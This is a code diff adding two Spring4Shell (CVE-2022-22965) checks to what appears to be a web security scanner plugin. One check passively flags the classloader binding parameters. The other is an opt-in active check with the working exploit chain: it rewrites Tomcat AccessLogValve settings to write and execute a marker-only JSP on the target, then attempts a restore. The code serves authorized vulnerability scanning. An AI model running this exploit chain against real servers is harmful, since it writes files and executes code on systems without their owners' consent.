@@ -1,4 +1,5 @@
 import { continueWith, defineCheck, done, Severity, type Finding } from "engine";
+import type { Request, RequestSpec } from "caido:utils";
 
 import { createOobCheck } from "../_shared/oob-check";
 import { extractParameters, type Parameter } from "../../utils";
@@ -241,6 +242,225 @@ export const rceRecon = defineCheck<ReconState>(({ step }) => {
     },
     dedupeKey: keyStrategy().withMethod().withHost().withPort().withPath().build(),
     initState: () => ({ targets: [], targetIndex: 0, wrapperIndex: 0, startMarker: "", endMarker: "" }),
+    when: () => true,
+  };
+});
+
+// ===========================================================================
+// Spring4Shell passive watch — observe the data-binding path (no requests)
+// ===========================================================================
+//
+// Ported from the v2.0.x line. Passively flags requests whose parameter names
+// reach `class.module.classLoader` (the CVE-2022-22965 data-binding sink),
+// highlighting the Tomcat AccessLogValve property chain when present. No
+// parameter VALUES are ever copied into the finding, and no request is sent —
+// it is a candidate signal for manual review, not proof of vulnerability.
+
+type Spring4ShellField = { source: string; valve: boolean };
+
+const SPRING4SHELL_VALVE_PROPS =
+  /^class\.module\.classloader\.resources\.context\.parent\.pipeline\.first\.(?:pattern|suffix|directory|prefix|filedateformat)$/;
+
+function spring4ShellObservedFields(request: Request): Spring4ShellField[] {
+  const fields: Spring4ShellField[] = [];
+  const add = (name: string, source: string): void => {
+    let normalized = String(name).toLowerCase();
+    try {
+      normalized = decodeURIComponent(normalized);
+    } catch {
+      /* keep the already-decoded form */
+    }
+    if (/^class\.module\.classloader(?:\.|$)/.test(normalized)) {
+      fields.push({ source, valve: SPRING4SHELL_VALVE_PROPS.test(normalized) });
+    }
+  };
+  for (const name of new URLSearchParams((request.getQuery() ?? "").replace(/^\?/, "")).keys()) {
+    add(name, "query");
+  }
+  const contentType = (request.getHeader("content-type") ?? []).join(";").toLowerCase();
+  const body = (request.getBody()?.toText() ?? "").slice(0, 65536);
+  if (contentType.includes("application/x-www-form-urlencoded")) {
+    for (const name of new URLSearchParams(body).keys()) add(name, "form body");
+  } else if (contentType.includes("multipart/form-data")) {
+    for (const match of body.matchAll(/\bname="([^"]{1,512})"/gi)) add(match[1]!, "multipart form");
+  }
+  return fields;
+}
+
+export const spring4shellPassive = defineCheck<Record<string, never>>(({ step }) => {
+  step("inspect", (state, context) => {
+    const fields = spring4ShellObservedFields(context.target.request);
+    if (fields.length === 0) return done({ state });
+    const valve = fields.some((field) => field.valve);
+    const sources = [...new Set(fields.map((field) => field.source))].join(" and ");
+    const finding: Finding = {
+      name: valve
+        ? "Spring4Shell AccessLogValve exploit path observed"
+        : "Spring4Shell classloader binding path observed",
+      description:
+        `CVE-2022-22965 candidate: a ${sources} parameter reaches \`class.module.classLoader\`` +
+        `${valve ? " and the Tomcat AccessLogValve property chain" : ""}. This is an observed request ` +
+        `pattern, not proof that the endpoint binds the field or that the server is vulnerable. The reported ` +
+        `exploit also requires a vulnerable Spring version, JDK 9+ and a compatible WAR/container deployment. ` +
+        `Use the separately selected JSP proof check only with authorization for a server-side file write. ` +
+        `No parameter values are copied into this finding.`,
+      severity: Severity.INFO,
+      validationStatus: "suspected",
+      correlation: { requestID: context.target.request.getId(), locations: [] },
+    };
+    return done({ findings: [finding], state });
+  });
+
+  return {
+    metadata: {
+      id: "spring4shell-passive",
+      name: "Spring4Shell Passive Watch",
+      description:
+        "Observes CVE-2022-22965 data-binding parameter paths in query and form traffic; candidate only, no requests sent",
+      type: "passive",
+      tags: [Tags.FRAMEWORK, Tags.RCE, Tags.INFORMATION_DISCLOSURE],
+      severities: [Severity.INFO],
+      aggressivity: { minRequests: 0, maxRequests: 0 },
+    },
+    dedupeKey: keyStrategy().withHost().withPort().withPath().build(),
+    initState: () => ({}),
+    when: () => true,
+  };
+});
+
+// ===========================================================================
+// Spring4Shell JSP proof — explicit opt-in, writes a MARKER-ONLY JSP
+// ===========================================================================
+//
+// Ported from the v2.0.x line. This is the one active check that writes to the
+// target, so it is gated behind `config.allowSpring4ShellWriteProbe === true`
+// (set only via the per-scan JSP write opt-in; apiStartActiveScan rejects
+// selecting the check without it). The written JSP prints a unique marker and
+// attempts to self-delete — it accepts NO commands (no Runtime.exec, no cmd
+// parameter), so it proves the file-write/JSP-execution path without planting
+// a usable webshell. Best-effort restore of common Tomcat access-log settings
+// runs in a finally block.
+
+const SPRING4SHELL_VALVE = "class.module.classLoader.resources.context.parent.pipeline.first.";
+
+export function spring4ShellFormSpec(request: Request, fields: Record<string, string>): RequestSpec {
+  const spec = request.toSpec();
+  const encoded = new URLSearchParams(
+    Object.entries(fields).map(([name, value]): [string, string] => [SPRING4SHELL_VALVE + name, value]),
+  ).toString();
+  if (/^(?:GET|HEAD)$/i.test(request.getMethod() ?? "")) {
+    spec.setMethod("GET");
+    const original = (request.getQuery() ?? "").replace(/^\?/, "");
+    spec.setQuery(original ? `${original}&${encoded}` : encoded);
+    spec.setBody("");
+    return spec;
+  }
+  spec.setMethod("POST");
+  spec.setHeader("Content-Type", "application/x-www-form-urlencoded");
+  spec.setBody(encoded);
+  return spec;
+}
+
+const spring4ShellDelay = (ms: number): Promise<void> => new Promise((resolve) => setTimeout(resolve, ms));
+
+export const spring4shellJspProof = defineCheck<Record<string, never>>(({ step }) => {
+  step("prove", async (state, context) => {
+    if (context.config?.allowSpring4ShellWriteProbe !== true) return done({ state });
+    const source = context.target.request;
+    const nonce = randomHex(8);
+    const filename = `offensia-s4s-${nonce}.jsp`;
+    const marker = `OFFENSIA_S4S_PROOF:${nonce}`;
+    const jspPath = `/${filename}`;
+    const getSpec = (path: string): RequestSpec => {
+      const spec = source.toSpec();
+      spec.setMethod("GET");
+      spec.setPath(path);
+      spec.setQuery("");
+      spec.setBody("");
+      return spec;
+    };
+
+    // Never overwrite an existing resource, including a soft-404 returning 200.
+    const preflight = await context.sdk.requests.send(getSpec(jspPath));
+    if (preflight.response?.getCode() !== 404) return done({ state });
+
+    let changed = false;
+    try {
+      const pattern =
+        `%{X-OffensIA-S4S-Open}i out.print("${marker}"); ` +
+        `new java.io.File(application.getRealPath(request.getServletPath())).delete(); %{X-OffensIA-S4S-Close}i`;
+      changed = true;
+      const setup = spring4ShellFormSpec(source, {
+        pattern,
+        suffix: ".jsp",
+        directory: "webapps/ROOT",
+        prefix: filename.slice(0, -4),
+        fileDateFormat: "",
+      });
+      setup.setHeader("X-OffensIA-S4S-Open", "<%");
+      setup.setHeader("X-OffensIA-S4S-Close", "%>//");
+      await context.sdk.requests.send(setup);
+      // Tomcat re-checks access-log rotation at most once per second; wait for
+      // the changed fileDateFormat to reopen the log at the JSP destination.
+      await spring4ShellDelay(1200);
+      const trigger = getSpec(source.getPath());
+      trigger.setHeader("X-OffensIA-S4S-Open", "<%");
+      trigger.setHeader("X-OffensIA-S4S-Close", "%>//");
+      await context.sdk.requests.send(trigger);
+    } finally {
+      if (changed) {
+        // The remote original values cannot be read through this vulnerability;
+        // restore Tomcat's usual access-log settings on a best-effort basis.
+        await context.sdk.requests.send(
+          spring4ShellFormSpec(source, {
+            pattern: "common",
+            suffix: ".txt",
+            directory: "logs",
+            prefix: "localhost_access_log",
+            fileDateFormat: ".yyyy-MM-dd",
+          }),
+        );
+      }
+    }
+
+    for (let attempt = 0; attempt < 5; attempt++) {
+      if (attempt) await spring4ShellDelay(1000);
+      const verified = await context.sdk.requests.send(getSpec(jspPath));
+      const text = verified.response?.getBody()?.toText() ?? "";
+      if (verified.response?.getCode() === 200 && text.includes(marker)) {
+        const finding: Finding = {
+          name: "Spring4Shell (CVE-2022-22965) JSP execution confirmed",
+          description:
+            `A unique marker was written through the Tomcat AccessLogValve and returned by \`${jspPath}\` as an ` +
+            `executed JSP. The JSP contains only a fixed marker print and a self-delete attempt; it accepts no ` +
+            `commands. This proves the reported server-side file-write and JSP execution path. The check tried to ` +
+            `restore common Tomcat access-log settings but cannot recover a custom original configuration — verify ` +
+            `the log configuration and remove \`${jspPath}\` manually if it remains.`,
+          // The monorepo validation vocabulary has no "confirmed"; "exploitable"
+          // is its strongest status for proven code execution.
+          severity: Severity.CRITICAL,
+          validationStatus: "exploitable",
+          correlation: { requestID: verified.request.getId(), locations: [] },
+        };
+        return done({ findings: [finding], state });
+      }
+    }
+    return done({ state });
+  });
+
+  return {
+    metadata: {
+      id: "spring4shell-jsp-proof",
+      name: "Spring4Shell JSP Proof (writes server file)",
+      description:
+        "Explicit opt-in only: changes Tomcat access-log settings, writes a marker-only JSP, checks execution, then attempts restore and self-delete",
+      type: "active",
+      tags: [Tags.FRAMEWORK, Tags.RCE],
+      severities: [Severity.CRITICAL],
+      aggressivity: { minRequests: 5, maxRequests: 6 },
+    },
+    dedupeKey: keyStrategy().withHost().withPort().withPath().build(),
+    initState: () => ({}),
     when: () => true,
   };
 });
